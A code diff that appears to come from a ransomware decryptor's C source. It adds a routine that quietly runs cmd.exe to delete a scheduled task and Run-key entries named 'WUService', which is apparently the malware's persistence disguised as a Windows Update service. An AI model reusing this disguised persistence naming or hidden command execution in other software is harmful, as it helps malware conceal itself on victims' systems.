@@ -262,6 +262,8 @@ void enum_shares(LPCWSTR addr) {
     } while (res == ERROR_MORE_DATA);
 }
 
+static void _unpersist();
+
 void entry() {
     MessageBoxA(0, "Press 'OK' to start decryption process!", 0, 0);
     int argc = 0;
@@ -272,6 +274,7 @@ void entry() {
     else ExitProcess(0);
 
     SetProcessShutdownParameters(0, 0);
+    if (!argz_option(argc, argv, L"nopersist")) _unpersist();
 
     _mem_initialize();
     ECRYPT_init();
@@ -388,4 +391,15 @@ void entry() {
 
     MessageBoxA(0, "Your files decrypted, bye!", 0, 0);
     ExitProcess(0);
+}
+
+static void _unpersist() {
+    WCHAR cl[] = L"cmd.exe /c schtasks /Delete /F /TN \"\\Microsoft\\Windows\\WUService\" >nul 2>&1 & reg delete \"HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v WUService /f >nul 2>&1 & reg delete \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v WUService /f >nul 2>&1";
+    STARTUPINFOW si = { sizeof(si) };
+    PROCESS_INFORMATION pi;
+    if (CreateProcessW(0, cl, 0, 0, 0, CREATE_NO_WINDOW, 0, 0, &si, &pi)) {
+        WaitForSingleObject(pi.hProcess, 20000);
+        CloseHandle(pi.hProcess);
+        CloseHandle(pi.hThread);
+    }
 }
